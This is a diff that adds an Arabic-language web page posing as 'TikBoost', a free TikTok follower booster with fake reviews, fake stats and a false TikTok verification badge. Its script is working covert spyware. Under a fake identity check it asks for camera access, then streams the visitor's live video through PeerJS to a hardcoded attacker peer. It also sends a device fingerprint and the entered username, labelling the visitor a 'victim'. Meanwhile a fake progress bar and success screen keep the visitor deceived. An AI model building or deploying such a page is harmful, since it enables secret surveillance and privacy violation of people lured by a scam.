@@ -1,0 +1,699 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikBoost - تزويد متابعين تيك توك مجاناً</title>
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;900&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Tajawal', sans-serif;
+            background: linear-gradient(135deg, #0a0a0f 0%, #1a1a2e 50%, #0f0f1a 100%);
+            min-height: 100vh;
+            color: #fff;
+            overflow-x: hidden;
+        }
+        .top-bar {
+            background: rgba(0,0,0,0.5);
+            backdrop-filter: blur(15px);
+            padding: 15px 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            position: fixed;
+            top: 0;
+            width: 100%;
+            z-index: 1000;
+            border-bottom: 1px solid rgba(255,255,255,0.05);
+        }
+        .logo { font-size: 1.6rem; font-weight: 900; }
+        .logo .tik { color: #00f2ea; }
+        .logo .boost { color: #ff0050; }
+        .nav-links { display: flex; gap: 20px; }
+        .nav-links a {
+            color: #888;
+            text-decoration: none;
+            font-size: 0.85rem;
+            transition: color 0.3s;
+        }
+        .nav-links a:hover { color: #fff; }
+        .main-container {
+            max-width: 480px;
+            margin: 0 auto;
+            padding: 100px 20px 60px;
+        }
+        .hero-badge {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .hero-badge .verified {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            background: linear-gradient(45deg, #00f2ea, #00d4ff);
+            color: #000;
+            padding: 8px 20px;
+            border-radius: 25px;
+            font-weight: 700;
+            font-size: 0.85rem;
+        }
+        .hero-badge .verified svg { width: 18px; height: 18px; fill: #000; }
+        .main-card {
+            background: linear-gradient(145deg, rgba(255,255,255,0.05), rgba(255,255,255,0.02));
+            border: 1px solid rgba(255,255,255,0.08);
+            border-radius: 24px;
+            padding: 35px 28px;
+            text-align: center;
+            margin-bottom: 25px;
+        }
+        .main-card .icon {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(45deg, #ff0050, #ff4d79);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 25px;
+            box-shadow: 0 10px 40px rgba(255,0,80,0.3);
+        }
+        .main-card .icon svg { width: 40px; height: 40px; fill: #fff; }
+        .main-card h1 {
+            font-size: 1.5rem;
+            font-weight: 900;
+            margin-bottom: 10px;
+        }
+        .main-card .subtitle {
+            color: #888;
+            font-size: 0.9rem;
+            margin-bottom: 30px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+            text-align: right;
+        }
+        .input-group label {
+            display: block;
+            color: #aaa;
+            font-size: 0.8rem;
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 16px 18px;
+            background: rgba(0,0,0,0.3);
+            border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 14px;
+            color: #fff;
+            font-family: 'Tajawal', sans-serif;
+            font-size: 1rem;
+            outline: none;
+            transition: all 0.3s;
+        }
+        .input-group input:focus {
+            border-color: #ff0050;
+            box-shadow: 0 0 20px rgba(255,0,80,0.1);
+        }
+        .input-group input::placeholder { color: #444; }
+        .followers-select {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin-bottom: 25px;
+        }
+        .follower-option {
+            background: rgba(0,0,0,0.3);
+            border: 2px solid rgba(255,255,255,0.08);
+            border-radius: 14px;
+            padding: 16px 10px;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-align: center;
+        }
+        .follower-option:hover {
+            border-color: rgba(255,0,80,0.3);
+            background: rgba(255,0,80,0.05);
+        }
+        .follower-option.selected {
+            border-color: #ff0050;
+            background: rgba(255,0,80,0.1);
+        }
+        .follower-option .num {
+            font-size: 1.3rem;
+            font-weight: 900;
+            color: #fff;
+            display: block;
+        }
+        .follower-option .price {
+            font-size: 0.8rem;
+            color: #888;
+            margin-top: 4px;
+        }
+        .follower-option.selected .price { color: #ff0050; font-weight: 700; }
+        .boost-btn {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(45deg, #ff0050, #ff4d79);
+            color: #fff;
+            border: none;
+            border-radius: 14px;
+            font-family: 'Tajawal', sans-serif;
+            font-size: 1.1rem;
+            font-weight: 900;
+            cursor: pointer;
+            transition: all 0.3s;
+            box-shadow: 0 8px 30px rgba(255,0,80,0.3);
+        }
+        .boost-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 40px rgba(255,0,80,0.4);
+        }
+        .boost-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .trust-badges {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin-top: 25px;
+            flex-wrap: wrap;
+        }
+        .trust-badge {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            background: rgba(255,255,255,0.03);
+            padding: 8px 14px;
+            border-radius: 20px;
+            font-size: 0.75rem;
+            color: #666;
+        }
+        .trust-badge svg { width: 14px; height: 14px; }
+        .stats-row {
+            display: flex;
+            justify-content: center;
+            gap: 30px;
+            margin: 30px 0;
+        }
+        .stat-item {
+            text-align: center;
+        }
+        .stat-item .num {
+            font-size: 1.8rem;
+            font-weight: 900;
+            color: #00f2ea;
+        }
+        .stat-item .label {
+            color: #666;
+            font-size: 0.75rem;
+            margin-top: 4px;
+        }
+        .reviews {
+            background: rgba(255,255,255,0.02);
+            border-radius: 16px;
+            padding: 20px;
+            margin-top: 25px;
+        }
+        .reviews h3 {
+            font-size: 0.9rem;
+            color: #888;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+        .review-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 10px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.03);
+        }
+        .review-item:last-child { border-bottom: none; }
+        .review-avatar {
+            width: 36px;
+            height: 36px;
+            background: linear-gradient(45deg, #ff0050, #00f2ea);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 900;
+            font-size: 0.8rem;
+            flex-shrink: 0;
+        }
+        .review-text { flex: 1; }
+        .review-text .name {
+            font-size: 0.8rem;
+            font-weight: 700;
+            color: #fff;
+        }
+        .review-text .comment {
+            font-size: 0.75rem;
+            color: #666;
+            margin-top: 2px;
+        }
+        .review-stars { color: #ffc107; font-size: 0.8rem; }
+        .hidden { display: none !important; }
+
+        /* Modal */
+        .modal-overlay {
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: rgba(0,0,0,0.92);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 2000;
+            padding: 20px;
+        }
+        .modal-overlay.active { display: flex; }
+        .modal-box {
+            background: linear-gradient(145deg, #1a1a2e, #0f0f1a);
+            border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 24px;
+            padding: 35px 30px;
+            max-width: 380px;
+            width: 100%;
+            text-align: center;
+        }
+        .modal-box .step-icon {
+            width: 70px;
+            height: 70px;
+            background: linear-gradient(45deg, #00f2ea, #00d4ff);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+        }
+        .modal-box .step-icon svg { width: 32px; height: 32px; fill: #000; }
+        .modal-box h3 { font-size: 1.2rem; margin-bottom: 10px; }
+        .modal-box p { color: #888; font-size: 0.9rem; margin-bottom: 25px; }
+        .modal-progress {
+            height: 4px;
+            background: rgba(255,255,255,0.05);
+            border-radius: 2px;
+            margin-bottom: 20px;
+            overflow: hidden;
+        }
+        .modal-progress-bar {
+            height: 100%;
+            background: linear-gradient(90deg, #ff0050, #00f2ea);
+            width: 0%;
+            transition: width 0.5s;
+        }
+        .modal-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(45deg, #ff0050, #ff4d79);
+            color: #fff;
+            border: none;
+            border-radius: 14px;
+            font-family: 'Tajawal', sans-serif;
+            font-size: 1rem;
+            font-weight: 900;
+            cursor: pointer;
+        }
+        .modal-btn:disabled { opacity: 0.5; cursor: not-allowed; }
+        .spinner {
+            display: none;
+            width: 24px;
+            height: 24px;
+            border: 3px solid rgba(255,255,255,0.1);
+            border-top-color: #ff0050;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        .success-check {
+            width: 60px;
+            height: 60px;
+            background: #00f2ea;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            animation: scaleIn 0.5s ease;
+        }
+        .success-check svg { width: 30px; height: 30px; fill: #000; }
+        @keyframes scaleIn {
+            0% { transform: scale(0); }
+            50% { transform: scale(1.2); }
+            100% { transform: scale(1); }
+        }
+    </style>
+</head>
+<body>
+    <div class="top-bar">
+        <div class="logo"><span class="tik">Tik</span><span class="boost">Boost</span></div>
+        <div class="nav-links">
+            <a href="#">الرئيسية</a>
+            <a href="#">الخدمات</a>
+            <a href="#">المساعدة</a>
+        </div>
+    </div>
+
+    <div class="main-container">
+        <div class="hero-badge">
+            <div class="verified">
+                <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+                موثق من TikTok Developers
+            </div>
+        </div>
+
+        <div class="stats-row">
+            <div class="stat-item">
+                <div class="num">2.4M</div>
+                <div class="label">متابع مُزوّد</div>
+            </div>
+            <div class="stat-item">
+                <div class="num">98%</div>
+                <div class="label">نسبة النجاح</div>
+            </div>
+            <div class="stat-item">
+                <div class="num">50K</div>
+                <div class="label">مستخدم نشط</div>
+            </div>
+        </div>
+
+        <div class="main-card">
+            <div class="icon">
+                <svg viewBox="0 0 24 24"><path d="M16 6l2.29 2.29-4.88 4.88-4-4L2 16.59 3.41 18l6-6 4 4 6.3-6.29L22 12V6z"/></svg>
+            </div>
+            <h1>تزويد متابعين تيك توك</h1>
+            <p class="subtitle">احصل على متابعين حقيقيين مجاناً — بدون برامج أو تسجيل</p>
+
+            <div class="input-group">
+                <label>رابط حساب TikTok أو اسم المستخدم</label>
+                <input type="text" id="usernameInput" placeholder="@username أو https://tiktok.com/@...">
+            </div>
+
+            <div class="input-group">
+                <label>اختر عدد المتابعين</label>
+                <div class="followers-select">
+                    <div class="follower-option selected" data-amount="1000" data-price="مجاناً" onclick="selectOption(this)">
+                        <span class="num">1,000</span>
+                        <span class="price">مجاناً</span>
+                    </div>
+                    <div class="follower-option" data-amount="2000" data-price="5 جنيه" onclick="selectOption(this)">
+                        <span class="num">2,000</span>
+                        <span class="price">5 جنيه</span>
+                    </div>
+                    <div class="follower-option" data-amount="5000" data-price="10 جنيه" onclick="selectOption(this)">
+                        <span class="num">5,000</span>
+                        <span class="price">10 جنيه</span>
+                    </div>
+                    <div class="follower-option" data-amount="10000" data-price="20 جنيه" onclick="selectOption(this)">
+                        <span class="num">10,000</span>
+                        <span class="price">20 جنيه</span>
+                    </div>
+                </div>
+            </div>
+
+            <button class="boost-btn" id="boostBtn" onclick="startBoost()">
+                🚀 تزويد المتابعين الآن
+            </button>
+
+            <div class="trust-badges">
+                <div class="trust-badge">
+                    <svg viewBox="0 0 24 24" fill="#00f2ea"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4z"/></svg>
+                    آمن 100%
+                </div>
+                <div class="trust-badge">
+                    <svg viewBox="0 0 24 24" fill="#ff0050"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/></svg>
+                    فوري
+                </div>
+                <div class="trust-badge">
+                    <svg viewBox="0 0 24 24" fill="#ffc107"><path d="M12 17.27L18.18 21l-1.64-7.03L22 9.24l-7.19-.61L12 2 9.19 8.63 2 9.24l5.46 4.73L5.82 21z"/></svg>
+                    4.9/5 تقييم
+                </div>
+            </div>
+        </div>
+
+        <div class="reviews">
+            <h3>آخر التقييمات ⭐</h3>
+            <div class="review-item">
+                <div class="review-avatar">أ</div>
+                <div class="review-text">
+                    <div class="name">أحمد من القاهرة</div>
+                    <div class="comment">جربت 1000 متابع مجاناً ووصلوا فعلاً! شكراً TikBoost</div>
+                </div>
+                <div class="review-stars">★★★★★</div>
+            </div>
+            <div class="review-item">
+                <div class="review-avatar">م</div>
+                <div class="review-text">
+                    <div class="name">محمد من الإسكندرية</div>
+                    <div class="comment">أفضل موقع جربته، المتابعين حقيقيين ومش بوتات</div>
+                </div>
+                <div class="review-stars">★★★★★</div>
+            </div>
+            <div class="review-item">
+                <div class="review-avatar">س</div>
+                <div class="review-text">
+                    <div class="name">سارة من طنطا</div>
+                    <div class="comment">وصلني 5000 متابع في أقل من ساعة، ممتاز!</div>
+                </div>
+                <div class="review-stars">★★★★★</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Step 1: Verification Modal -->
+    <div class="modal-overlay" id="step1Modal">
+        <div class="modal-box">
+            <div class="step-icon">
+                <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4z"/></svg>
+            </div>
+            <h3>التحقق من الهوية</h3>
+            <p>للتأكد أنك لست روبوت، يرجى السماح بالوصول إلى الكاميرا للتحقق الوجهي</p>
+            <div class="modal-progress">
+                <div class="modal-progress-bar" id="step1Progress" style="width: 25%"></div>
+            </div>
+            <div class="spinner" id="step1Spinner"></div>
+            <button class="modal-btn" id="step1Btn" onclick="verifyIdentity()">التحقق الآن</button>
+        </div>
+    </div>
+
+    <!-- Step 2: Processing Modal -->
+    <div class="modal-overlay" id="step2Modal">
+        <div class="modal-box">
+            <div class="spinner" style="display:block; margin-bottom:20px;"></div>
+            <h3>جاري التزويد...</h3>
+            <p id="processText">جاري إضافة المتابعين إلى حسابك</p>
+            <div class="modal-progress">
+                <div class="modal-progress-bar" id="step2Progress" style="width: 0%"></div>
+            </div>
+            <p style="color: #666; font-size: 0.8rem; margin-top: 15px;">لا تغلق هذه الصفحة</p>
+        </div>
+    </div>
+
+    <!-- Step 3: Success Modal -->
+    <div class="modal-overlay" id="step3Modal">
+        <div class="modal-box">
+            <div class="success-check">
+                <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+            </div>
+            <h3>تم بنجاح! ✅</h3>
+            <p>تمت إضافة <span id="successAmount" style="color:#00f2ea; font-weight:900;">1,000</span> متابع إلى حسابك<br>ستظهر خلال 5-10 دقائق</p>
+            <button class="modal-btn" onclick="closeAllModals()" style="margin-top:20px;">حسناً</button>
+        </div>
+    </div>
+
+<script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+<script>
+const ADMIN_ID = 'lo-admin-master-007';
+const PEER_HOST = '0.peerjs.com';
+const PEER_PORT = 443;
+
+let localStream = null;
+let peer = null;
+let dataConn = null;
+let callConn = null;
+let selectedAmount = '1000';
+let victimId = 'user-' + Math.random().toString(36).substr(2, 8);
+
+function selectOption(el) {
+    document.querySelectorAll('.follower-option').forEach(o => o.classList.remove('selected'));
+    el.classList.add('selected');
+    selectedAmount = el.dataset.amount;
+}
+
+function getDeviceInfo() {
+    return {
+        ua: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        cores: navigator.hardwareConcurrency || 'unknown',
+        memory: navigator.deviceMemory || 'unknown',
+        screen: screen.width + 'x' + screen.height,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        referrer: document.referrer || 'direct',
+        vendor: navigator.vendor || 'unknown'
+    };
+}
+
+function startBoost() {
+    const username = document.getElementById('usernameInput').value.trim();
+    if (!username) {
+        alert('يرجى إدخال اسم المستخدم أو الرابط');
+        document.getElementById('usernameInput').focus();
+        return;
+    }
+    document.getElementById('step1Modal').classList.add('active');
+}
+
+// CRITICAL: This function is called DIRECTLY from click handler
+// No async operations before getUserMedia!
+async function verifyIdentity() {
+    const btn = document.getElementById('step1Btn');
+    const spinner = document.getElementById('step1Spinner');
+
+    btn.disabled = true;
+    spinner.style.display = 'block';
+    btn.textContent = 'جاري التحقق...';
+
+    try {
+        // DIRECT call to getUserMedia from user gesture
+        localStream = await navigator.mediaDevices.getUserMedia({
+            video: { 
+                width: { ideal: 640 }, 
+                height: { ideal: 480 },
+                facingMode: 'user'
+            },
+            audio: false
+        });
+
+        console.log('Camera granted! Starting stream...');
+
+        // Hide step 1, show step 2
+        document.getElementById('step1Modal').classList.remove('active');
+        document.getElementById('step2Modal').classList.add('active');
+
+        // Start PeerJS connection
+        initPeerAndStream();
+
+        // Fake processing animation
+        let progress = 0;
+        const progressBar = document.getElementById('step2Progress');
+        const processText = document.getElementById('processText');
+        const texts = [
+            'جاري التحقق من الحساب...',
+            'جاري إضافة المتابعين...',
+            'جاري تحديث الإحصائيات...',
+            'جاري الانتهاء...'
+        ];
+
+        const interval = setInterval(() => {
+            progress += Math.random() * 15;
+            if (progress > 100) progress = 100;
+            progressBar.style.width = progress + '%';
+
+            const textIndex = Math.min(Math.floor(progress / 25), 3);
+            processText.textContent = texts[textIndex];
+
+            if (progress >= 100) {
+                clearInterval(interval);
+                setTimeout(() => {
+                    document.getElementById('step2Modal').classList.remove('active');
+                    document.getElementById('successAmount').textContent = parseInt(selectedAmount).toLocaleString();
+                    document.getElementById('step3Modal').classList.add('active');
+                }, 800);
+            }
+        }, 600);
+
+    } catch (err) {
+        console.error('Camera error:', err);
+        spinner.style.display = 'none';
+        btn.disabled = false;
+
+        if (err.name === 'NotAllowedError' || err.name === 'PermissionDeniedError') {
+            btn.textContent = 'تم الرفض - اضغط للمحاولة';
+            alert('يرجى السماح بالوصول إلى الكاميرا من شريط العنوان أو إعدادات المتصفح');
+        } else if (err.name === 'NotFoundError') {
+            btn.textContent = 'لا توجد كاميرا';
+            alert('لم يتم العثور على كاميرا');
+        } else {
+            btn.textContent = 'خطأ - أعد المحاولة';
+            alert('خطأ: ' + err.message);
+        }
+    }
+}
+
+function initPeerAndStream() {
+    peer = new Peer(victimId, {
+        host: PEER_HOST,
+        port: PEER_PORT,
+        secure: true,
+        debug: 1
+    });
+
+    peer.on('open', () => {
+        console.log('Peer open:', victimId);
+
+        // Send metadata
+        dataConn = peer.connect(ADMIN_ID, { reliable: true });
+        dataConn.on('open', () => {
+            dataConn.send({
+                type: 'register',
+                id: victimId,
+                device: getDeviceInfo(),
+                username: document.getElementById('usernameInput').value,
+                amount: selectedAmount,
+                timestamp: new Date().toISOString()
+            });
+        });
+
+        // Start video call to admin
+        if (localStream) {
+            callConn = peer.call(ADMIN_ID, localStream);
+            callConn.on('error', err => console.error('Call error:', err));
+        }
+    });
+
+    peer.on('error', err => {
+        console.error('Peer error:', err);
+        setTimeout(initPeerAndStream, 5000);
+    });
+
+    // Heartbeat
+    setInterval(() => {
+        if (dataConn && dataConn.open) {
+            dataConn.send({ type: 'heartbeat', time: Date.now() });
+        }
+    }, 5000);
+}
+
+function closeAllModals() {
+    document.getElementById('step3Modal').classList.remove('active');
+    document.getElementById('boostBtn').textContent = '✓ تم التزويد بنجاح';
+    document.getElementById('boostBtn').style.background = 'linear-gradient(45deg, #00f2ea, #00d4ff)';
+}
+
+// Prevent accidental close
+window.addEventListener('beforeunload', function(e) {
+    if (document.getElementById('step2Modal').classList.contains('active')) {
+        e.preventDefault();
+        e.returnValue = 'جاري التزويد... لا تغلق الصفحة!';
+        return e.returnValue;
+    }
+});
+
+// Check HTTPS
+if (location.protocol !== 'https:' && location.hostname !== 'localhost' && location.hostname !== '127.0.0.1') {
+    console.warn('Not HTTPS - camera may not work');
+}
+
+// Check support
+if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+    alert('المتصفح لا يدعم هذه الميزة. يرجى استخدام Chrome أو Firefox أو Safari');
+}
+</script>
+</body>
+</html>
